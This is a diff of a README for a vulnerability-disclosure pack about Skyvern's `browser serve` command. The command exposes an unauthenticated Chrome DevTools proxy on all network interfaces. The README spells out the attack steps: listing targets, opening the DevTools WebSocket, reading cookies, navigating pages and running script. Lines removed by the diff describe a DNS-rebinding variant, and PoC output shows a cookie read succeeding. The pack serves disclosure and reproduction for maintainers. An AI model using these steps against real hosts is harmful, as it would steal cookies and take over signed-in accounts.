@@ -1,17 +1,19 @@
 # skyvern-cve — SKY-CDP-01 proof pack
 
-CVE submission pack for a confirmed design flaw in
+CVE submission pack for a design flaw in
 [Skyvern-AI/skyvern](https://github.com/Skyvern-AI/skyvern):
 `skyvern browser serve` publishes a Chrome DevTools Protocol (CDP) proxy on
-`0.0.0.0:9222` with no authentication unless the user passes `--api-key`, and
-the CLI prints a `127.0.0.1` URL.
+`0.0.0.0:9222` with no authentication unless the user passes `--api-key`, then
+prints a `127.0.0.1` URL. A peer on the same network gets full control of the
+served Chrome.
 
-Code-verified against `Skyvern-AI/skyvern` @ `8527dea` (2026-12-12) and
-**runtime-verified at module level**: the unmodified
-`skyvern/cli/core/unified_server.py` was executed on the audit host against a
-stand-in Chrome, and answered on the machine's LAN address with no credential
-(see [Runtime proof](#runtime-proof)). The CLI wiring that leaves the key
-unset, and a real cookie read, remain code-verified only.
+Code-verified against `Skyvern-AI/skyvern` @
+`8527dea885499bfc6022639c449423349c804cbe` and runtime-verified at module
+level: the unmodified `skyvern/cli/core/unified_server.py` was executed and
+answered on the machine's LAN address with no credential.
+
+Status: **CVE-ready pending final validation.** The real CLI and a real
+Chromium were run; the remaining gap is a second physical machine.
 
 ## Quick start
 
@@ -20,9 +22,9 @@ git clone https://github.com/Teycir/skyvern-cve.git && cd skyvern-cve
 ./reproduce_all.sh
 ```
 
-That is the whole reproduction. It clones Skyvern, builds a virtualenv,
-runs the static checks and the runtime proof, and ends with
-`ALL POCS PASSED`. Nothing else to install, no arguments.
+The runner fetches the pinned commit, checks that `HEAD` matches it, builds a
+virtualenv, runs eight static checks and the runtime proof, and ends with
+`ALL POCS PASSED`.
 
 For a live `skyvern browser serve` on another machine:
 
@@ -32,17 +34,19 @@ For a live `skyvern browser serve` on another machine:
 
 ## Contents
 
-- [Contents](#contents)
+- [Quick start](#quick-start)
 - [Timeline](#timeline)
 - [Vulnerabilities found](#vulnerabilities-found)
 - [The bug, simply](#the-bug-simply)
 - [Attack path](#attack-path)
+- [Secondary hypothesis (unverified)](#secondary-hypothesis-unverified)
 - [Potential harm](#potential-harm)
 - [Affected](#affected)
 - [Severity](#severity)
 - [What is proven (8527dea source)](#what-is-proven-8527dea-source)
 - [Runtime proof](#runtime-proof)
 - [What is not proven](#what-is-not-proven)
+- [Changes since v1](#changes-since-v1)
 - [Repo layout](#repo-layout)
 - [Reproduce](#reproduce)
 - [Report metadata](#report-metadata)
@@ -54,69 +58,81 @@ For a live `skyvern browser serve` on another machine:
 
 | UTC | Event | Proof |
 |---|---|---|
-| 2026-12-12 | Clone of `Skyvern-AI/skyvern` at `8527dea` (23.7k stars). Static audit of the API auth model, WebSockets, artifact signing, SSRF guards and CLI servers. | [`evidence/environment.txt`](evidence/environment.txt) |
-| 2026-12-12 | `skyvern browser serve` found to bind `0.0.0.0:9222` with optional auth and to print a loopback URL. Code excerpts captured. | [`evidence/source_snippets.txt`](evidence/source_snippets.txt) |
-| 2026-12-12 | Report written; pack built; PoCs added (static source check and live LAN/CDP probe). | [`cve-submission/report.md`](cve-submission/report.md) · [`pocs/`](pocs/) |
-| — | Vendor contact | not yet sent — see [Disclosure status](#disclosure-status) |
+| 2026-12-12 | Full audit of `8527dea` (23.7k stars). API auth model, WebSocket streams, artifact signing, SSRF guards and CLI servers reviewed; `browser serve` found without a browser guard on the bound interface. | [`evidence/environment.txt`](evidence/environment.txt) |
+| 2026-12-12 | Code excerpts captured and report written. | [`evidence/source_snippets.txt`](evidence/source_snippets.txt) · [`cve-submission/report.md`](cve-submission/report.md) |
+| 2026-12-12 | Pack v1 built; PoCs added. | tag `v1` |
+| 2026-12-13 | Runtime proof: the real module served CDP on the LAN address with no key, and returned 401 when a key was set. | [`evidence/poc_run.log`](evidence/poc_run.log) |
+| 2026-12-13 | Review pass. Rebinding demoted to a secondary hypothesis, CWE list narrowed, `--use-local-profile` claim checked in code, commit pinning fixed in the runner. | [Changes since v1](#changes-since-v1) |
+| 2026-12-13 | Real `skyvern browser serve` (skyvern 1.0.58, Chromium 158, no `--api-key`): LAN read of `/json/list`, CDP upgrade, test cookie read, page navigation. | [`evidence/poc_run_real.log`](evidence/poc_run_real.log) |
+| — | Vendor contact | not yet sent |
 
 ## Vulnerabilities found
 
 | ID | Vulnerability | Severity | CVSS 3.1 | Status |
 |---|---|---|---|---|
-| SKY-CDP-01 | `skyvern browser serve`: CDP proxy bound to `0.0.0.0:9222`, auth optional, prints `127.0.0.1` | High | 8.8 `CVSS:3.1/AV:A/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H` | Confirmed in source; not yet reported |
+| SKY-CDP-01 | `skyvern browser serve`: CDP proxy bound to `0.0.0.0:9222`, auth optional, prints `127.0.0.1` | High | 8.8 `CVSS:3.1/AV:A/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H` | Confirmed in source and reproduced at module level; not yet reported |
 
 ## The bug, simply
 
-`skyvern browser serve` starts a small web server in front of a Chrome that
-Skyvern controls. That server speaks CDP, the protocol that can read cookies,
-navigate pages and run JavaScript in the browser.
+`skyvern browser serve` starts a proxy in front of a Chrome that Skyvern
+controls. Behind the proxy is CDP, the protocol that reads cookies and drives
+pages.
 
-It listens on every network interface, not just the local machine. It asks for
-an API key only if the user passes `--api-key`. It then prints
-`http://127.0.0.1:9222`, so the user believes it is private.
+The proxy listens on every network interface. It asks for an API key only if
+the user passed `--api-key`. It then prints `http://127.0.0.1:9222`, so the
+user believes only this machine can reach it.
 
-Anyone on the same network can open `/json/list`, find the browser, and
-connect to `/devtools/...` with no key. They then act as the browser: they read
-the cookie jar and use every signed-in session.
+A peer on the same network can open `/json/list` and then `/devtools/...` with
+no key. It reads the cookie jar and acts as every signed-in account in that
+profile.
 
 ## Attack path
 
 ```text
-victim runs:  skyvern browser serve            (no --api-key, default port 9222)
-              -> UnifiedServer.start()
-              -> web.TCPSite(runner, "0.0.0.0", 9222)          unified_server.py:82
-              -> auth middleware: if self.config.api_key: ...  unified_server.py:42
-                 (api_key is None, so no check)
+victim runs:  skyvern browser serve              (no --api-key, default port 9222)
+              -> browser.py:2093  UnifiedServerConfig(api_key=api_key)   # None here
+              -> unified_server.py:82  web.TCPSite(runner, "0.0.0.0", 9222)
+              -> unified_server.py:42  if self.config.api_key: ...       # skipped
+              -> browser.py:2107  prints http://127.0.0.1:9222
 
 attacker on the same LAN:
-  GET  http://victim:9222/json/list          -> target list, no auth
+  GET  http://victim:9222/json/list              -> target list, no auth
   WS   ws://victim:9222/devtools/browser/<id>
-  {"id":1,"method":"Storage.getCookies"}
+  {"id":1,"method":"Storage.getCookies"}         -> cookie jar
   {"id":2,"method":"Page.navigate","params":{"url":"https://mail.example"}}
-  {"id":3,"method":"Runtime.evaluate","params":{"expression":"document.body.innerText"}}
-
-rebinding branch (no LAN access):
-  page at http://rebind.attacker.tld:9222/ , A record TTL 0
-  -> A record flips to 127.0.0.1
-  -> fetch('/json/list') is same-origin, WS upgrade has no Origin check
+  {"id":3,"method":"Runtime.evaluate","params":{"expression":"document.title"}}
 ```
+
+## Secondary hypothesis (unverified)
+
+The proxy also has no `Host` or `Origin` check. In theory a web page could
+reach `ws://127.0.0.1:9222/devtools/...` through DNS rebinding and skip the
+LAN step.
+
+This is **not** part of the score, the CWE list or the reproduction. It needs
+browser cache behaviour, private-network-access rules and a working reply
+path, and none of that was tested. `pocs/rebind.html` is a starting point for
+that experiment only. The LAN exposure stands on its own.
 
 ## Potential harm
 
-- **Confidentiality:** the full cookie jar and storage of the served Chrome,
-  including the copies of the user's logins made by `--use-local-profile`
-  (the docs say cookies and saved passwords are copied).
+- **Confidentiality:** the cookie jar and storage of the served profile. With
+  `--use-local-profile`, the selective copy takes the whole profile folder
+  except a cache denylist (`browser_launcher.py:124-140`), so Chrome's
+  `Login Data` file comes with it; the CLI reference says cookies and saved
+  passwords are copied. Whether a given saved password is usable depends on
+  the OS key store, which was not tested.
 - **Integrity:** navigation and script execution as the signed-in user, and
   file downloads to the host through CDP.
-- **Blast radius:** this browser is the one Skyvern Cloud drives, so the same
+- **Blast radius:** this is the browser Skyvern Cloud drives, so the same
   access reaches the Skyvern account pointed at it.
-- **Exposed users:** anyone who follows the documented quick start
-  (`skyvern browser serve`) on a laptop on a shared network, a Docker host
-  with a published port, or a cloud VM in a shared VPC.
+- **Exposed users:** anyone who follows the documented quick start on a
+  laptop on a shared network, a Docker host with a published port, or a cloud
+  VM in a shared VPC.
 
 ## Affected
 
-- `skyvern` CLI on `main` @ `8527dea` (2026-12-12)
+- `skyvern` CLI at `8527dea885499bfc6022639c449423349c804cbe` (2026-12-12)
 - Earlier releases that ship `cli/core/unified_server.py` and the
   `browser serve` command; not checked tag by tag
 - Any OS: the bind and the middleware are plain aiohttp code
@@ -124,38 +140,37 @@ rebinding branch (no LAN access):
 ## Severity
 
 - **High 8.8** — `CVSS:3.1/AV:A/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`
-- **9.6** if the DNS-rebinding path is counted as network (`AV:N`) with a user
-  action (`UI:R`).
-- Why `AV:A`: the certain path is an adjacent-network peer. Why `PR:N`: no
-  credential is needed when no key is configured.
+- Why `AV:A`: the attacker needs a position on the same network.
+- Why `PR:N`: no credential is needed when no key is configured.
+- Why `UI:N`: the victim does nothing beyond starting the documented command.
+- CWE: **CWE-306** (missing authentication for a critical function),
+  **CWE-1327** (binding to an unintended address), **CWE-284** (improper
+  access control). CWE-346 and CWE-942 apply only to the unverified rebinding
+  hypothesis and are not part of the score.
 
 ## What is proven (8527dea source)
 
-- `unified_server.py:82` binds `0.0.0.0` with the port from the config. The
-  bind string is a literal; no host option reaches it.
-- `unified_server.py:42` runs the key check only `if self.config.api_key:`.
-  With no key the middleware calls the handler.
-- `unified_server.py:75-86` registers `/json`, `/json/version`, `/json/list`,
-  `/json/protocol`, `/devtools/{path:.*}` and `/health`, all behind that
-  middleware.
-- `unified_server.py:158-190` forwards `/devtools/{path:.*}` to
-  `ws://127.0.0.1:{chrome_cdp_port}/devtools/{path}` with no path filter and no
-  `Origin` or `Host` check.
-- `browser.py:1897` declares `serve` with `api_key: str | None = typer.Option(None, ...)`
-  and no `--host` option (grep for `host` in the signature returns 0).
-- `browser.py:1980-1981` calls `_require_tunnel_api_key(api_key)` only under
-  `if tunnel:`.
-- `browser.py:2103-2106` prints `server_url: http://127.0.0.1:{port}` and
-  `cdp_ws_url: ws://127.0.0.1:{port}/devtools/browser/{id}`.
-- `docs/browsers.mdx:414-424` warns about the tunnel URL only. The LAN
-  exposure is not documented.
-- Chrome itself is not the exposure: it starts with
-  `--remote-debugging-port` on loopback; the proxy publishes it.
+- `browser.py:1894` registers `skyvern browser serve`.
+- `browser.py:1916-1920` — `--api-key` is `str | None = typer.Option(None, ...)`.
+- `browser.py:1980-1981` — only `--tunnel` calls `_require_tunnel_api_key`.
+- `browser.py:2093-2098` — the key is passed to
+  `UnifiedServerConfig(port=..., chrome_cdp_port=..., api_key=api_key)`, so the
+  CLI is what decides whether auth exists.
+- `unified_server.py:82` — `web.TCPSite(self._runner, "0.0.0.0", port)`, a
+  literal; there is no host option.
+- `unified_server.py:42` — the key check runs only `if self.config.api_key:`.
+- `unified_server.py:75-86` — `/json`, `/json/version`, `/json/list`,
+  `/json/protocol`, `/devtools/{path:.*}`, `/health`.
+- `unified_server.py:158-196` — `/devtools/{path:.*}` forwards to
+  `ws://127.0.0.1:{chrome_cdp_port}/devtools/{path}` with no filter.
+- `browser.py:2107-2108` — prints `http://127.0.0.1:{port}` and
+  `ws://127.0.0.1:{port}/devtools/browser/{id}`.
+- `docs/browsers.mdx:419` — the warning covers the ngrok tunnel only.
 
 ## Runtime proof
 
-On 2026-12-12 the real module was imported from the checkout and started with
-`api_key=None`, a stand-in Chrome, and ephemeral ports:
+The runner executes the real module with `api_key=None` and a stand-in Chrome,
+on ephemeral ports:
 
 ```bash
 ./reproduce_all.sh
@@ -169,39 +184,60 @@ started real UnifiedServer on port 33333 with api_key=None
 PASS 1: TCP connect to 192.168.1.106:33333 succeeded (socket is not loopback-only)
 PASS 2: GET /json/list -> 200 with no x-api-key, 1 target(s)
         attacker gets: ws://192.168.1.106:33333/devtools/page/SKY-CDP-01-PAGE
-2026-12-13 00:07:38 [info     ] CDP WebSocket connection request chrome_ws_url=ws://127.0.0.1:35193/devtools/page/SKY-CDP-01-PAGE client_host=192.168.1.106:33333 path=page/SKY-CDP-01-PAGE
-2026-12-13 00:07:38 [info     ] CDP WebSocket connected to Chrome path=page/SKY-CDP-01-PAGE
 PASS 3: /devtools WebSocket upgraded and relayed the CDP message, no auth
-note: listener cleanup timed out after 2s, which is expected with an open CDP socket
-2026-12-13 00:07:40 [warning  ] Unauthorized request: invalid or missing API key method=GET path=/json/list remote=192.168.1.106
 PASS 4: control — with api_key set, the same request gets 401
-        (with the key: 200)
-note: listener cleanup timed out after 2s, which is expected with an open CDP socket
-note: listener cleanup timed out after 2s, which is expected with an open CDP socket
 RESULT: 0 failure(s)
 RUNTIME PROOF: the real module serves CDP on the LAN with no credential
 ```
 
-The server's own log line shows the connection arriving on the LAN address:
-`client_host=192.168.1.106:33333` (port varies per run).
+The control matters: the same code with `api_key="s3cret"` returns 401 without
+the header and 200 with it. The only thing between a peer and CDP is the flag.
 
-The control run matters: the same code with `api_key="s3cret"` returns 401
-without the header and 200 with it. So the only thing between a LAN peer and
-CDP is whether the user passed a flag.
+### Real CLI and real Chrome
 
-Not covered by this run: the CLI decision that leaves `api_key` unset
-(static checks 2 and 4), and reading a real cookie jar (the stand-in echoes
-messages instead).
+The command was then started for real on this host, with no `--api-key`:
+
+```bash
+skyvern browser serve --headless --port 9555 --chrome-path /snap/bin/chromium
+# skyvern 1.0.58, Chromium 158.0.8127.88
+# ss: LISTEN 0.0.0.0:9555   (proxy)  and  127.0.0.1:10555  (Chrome CDP)
+```
+
+`pocs/real_cli_probe.py 192.168.1.106 9555` then acted as a network peer
+([`evidence/poc_run_real.log`](evidence/poc_run_real.log)):
+
+```text
+PASS 1: GET /json/version -> 200 'Chrome/158.0.8127.88', no x-api-key
+PASS 2: GET /json/list -> 200, 2 target(s), no x-api-key
+PASS 3: /devtools WebSocket upgraded with no credential
+PASS 4: Runtime.evaluate ran in the page (title='before')
+PASS 5: Storage.getCookies returned the test cookie (1 cookie(s) in the jar)
+PASS 6: Page.navigate changed the page (title='after')
+REAL CLI PROOF: a network peer read cookies and drove the served Chrome with no credential
+```
+
+Limit: the client runs on the same machine and uses its LAN address. That
+proves the proxy is reachable off-loopback and that the served Chrome obeys
+CDP, but it is not a second-machine test.
 
 ## What is not proven
 
-- The full `skyvern browser serve` command was not run; only its server
-  module, with a stand-in Chrome. `pocs/lan_cdp_probe.py` has not been run
-  against a live `browser serve`.
-- The cookie read is from the CDP protocol definition. The runtime proof shows
-  the proxy relays a `Storage.getCookies` frame; it does not return a real
-  cookie jar.
-- The rebinding page was not run in a browser.
+- No second physical or virtual machine was used. The probe connects from this
+  host to its own LAN address.
+- The cookie read used a test cookie from the probe's own page, not a real
+  profile cookie or a logged-in site.
+- DNS rebinding was not tested, and is excluded from the severity.
+
+## Changes since v1
+
+| Change | Why |
+|---|---|
+| DNS rebinding moved to a secondary, unscored hypothesis | Browser assumptions were untested; LAN access is enough |
+| `pocs/rebind.html` keeps the socket open until replies arrive | v1 closed it right after sending |
+| CWE narrowed to 306, 1327, 284 | 346 and 942 belong to the rebinding hypothesis |
+| `reproduce_all.sh` pins and verifies `8527dea885…` | v1 cloned the default branch, which can move |
+| Static check 8 added: CLI passes `api_key` into `UnifiedServerConfig` | Proves the affected command starts the affected server |
+| `--use-local-profile` claim reworded | `Login Data` is copied (cache denylist checked); usability of passwords is untested |
 
 ## Repo layout
 
@@ -211,13 +247,14 @@ messages instead).
 - `cve-submission/advisory.md` — paste-ready GitHub advisory
 - `cve-submission/report.md` — full report
 - `cve-submission/attack-path-simple.md` — plain-language narrative
-- `pocs/check_source.py` — self-verifying static check of a checkout
+- `pocs/check_source.py` — eight static checks
 - `pocs/repro_bind_auth.py` — runs the real module with a stand-in Chrome
-- `pocs/requirements.txt` — aiohttp, httpx, structlog for that run
-- `pocs/lan_cdp_probe.py` — live probe: no-auth `/json` read and WS upgrade
-- `pocs/rebind.html` — DNS rebinding page
-- `reproduce_all.sh` — runs the checks, prints `ALL POCS PASSED`
-- `evidence/source_snippets.txt` — vulnerable code with line numbers
+- `pocs/requirements.txt` — aiohttp, httpx, structlog
+- `pocs/lan_cdp_probe.py` — light live probe: no-auth `/json` read and WS upgrade
+- `pocs/real_cli_probe.py` — drives a real `browser serve`: cookie read, navigation
+- `pocs/rebind.html` — untested rebinding page (secondary)
+- `reproduce_all.sh` — pinned fetch, venv, all checks, `ALL POCS PASSED`
+- `evidence/source_snippets.txt` — code with line numbers
 - `evidence/environment.txt` — commit, host, bind proof
 - `evidence/poc_run.log` — runtime proof output
 - `evidence/SHA256SUMS.txt`, `SHA256SUMS.txt` — integrity manifests
@@ -225,52 +262,48 @@ messages instead).
 ## Reproduce
 
 ```bash
-./reproduce_all.sh                       # everything, no arguments
-./reproduce_all.sh /path/to/skyvern      # reuse a checkout
+./reproduce_all.sh                       # pinned fetch + all checks
+./reproduce_all.sh /path/to/skyvern      # existing checkout (must be the pinned commit)
+./reproduce_all.sh --refresh             # drop a stale checkout and refetch
 ./reproduce_all.sh --host 192.168.1.20   # also probe a live serve
+./reproduce_all.sh --real 192.168.1.20   # drive a live serve: cookie read + navigation
 ```
 
-The runner does four things:
+The runner:
 
-1. uses `$SKYVERN_SRC`, a path you pass, or clones Skyvern into
-   `/tmp/skyvern-8527dea`;
-2. builds `.venv` and installs `pocs/requirements.txt` (aiohttp, httpx,
-   structlog);
-3. runs `pocs/check_source.py` (seven source facts) and
-   `pocs/repro_bind_auth.py` (the real module against a stand-in Chrome);
-4. with `--host`, runs `pocs/lan_cdp_probe.py` against a live
-   `skyvern browser serve`.
-
-The runtime step starts a server on an ephemeral port, connects over this
-machine's LAN address, prints the target list, upgrades a WebSocket, and
-repeats the request on a key-protected copy to get the 401 control. Reading
-cookies is left to the maintainers.
+1. fetches `8527dea885…` with `git fetch --depth 1 origin <sha>`, not a branch
+   head, and aborts unless `git rev-parse HEAD` matches;
+2. builds `.venv` and installs `pocs/requirements.txt`;
+3. runs the eight static checks and the runtime proof;
+4. with `--host`, probes a live `skyvern browser serve`.
 
 ## Report metadata
 
 | Field | Value |
 |---|---|
 | Target | `Skyvern-AI/skyvern`, CLI `browser serve` |
-| Commit | `8527dea` (2026-12-12) |
+| Commit | `8527dea885499bfc6022639c449423349c804cbe` (2026-12-12) |
 | Engagement dir | `~/Repos/skyvern-audit` (clone), `~/Repos/skyvern-cve` (pack) |
-| Generated (UTC) | 2026-12-12 |
-| Tested binaries | unmodified `unified_server.py` from `8527dea`, run on Python 3.12 with aiohttp 3.14.5 and a stand-in Chrome |
-| Scope | Source read of the serve command, unified server, docs; one pass over the API auth model, streams, artifact signing, SSRF guards and inbound webhooks |
-| Status | FINAL — SKY-CDP-01 code-verified and runtime-verified at module level |
-| Disclosure | Private GitHub advisory planned; not sent yet |
+| Generated (UTC) | 2026-12-13 |
+| Tested binaries | unmodified `unified_server.py` from `8527dea` with a stand-in Chrome; and the real skyvern 1.0.58 CLI with Chromium 158.0.8127.88 |
+| Scope | Source read of the serve command and server; one pass over the API auth model, streams, artifact signing, SSRF guards and inbound webhooks |
+| Status | CVE-ready pending final validation: real CLI + real Chrome from a second machine |
+| Disclosure | Private GitHub advisory prepared; not sent |
 
 ## Disclosure status
 
 Not yet reported. `SECURITY.md` names GitHub private vulnerability reporting
-as the channel, so the advisory text in `cve-submission/advisory.md` goes to
+as the channel, so `cve-submission/advisory.md` goes to
 <https://github.com/Skyvern-AI/skyvern/security/advisories/new>. No CVE was
-requested and no public issue was opened.
+requested and no public issue was opened. Novelty is not claimed: exposing a
+CDP endpoint is a known class, and this pack claims only that Skyvern's own
+proxy publishes it on every interface with auth off by default.
 
 ## Evidence
 
-- `evidence/source_snippets.txt` — seven excerpts with file and line numbers
-- `evidence/environment.txt` — commit, host, bind literal, optional-key proof,
-  absence of a `--host` option
+- `evidence/source_snippets.txt` — excerpts with file and line numbers
+- `evidence/environment.txt` — commit, host, bind literal, optional-key proof
+- `evidence/poc_run.log` — runtime proof output
 - `evidence/SHA256SUMS.txt` — manifest for `evidence/`
 - `SHA256SUMS.txt` — manifest for the pack
 
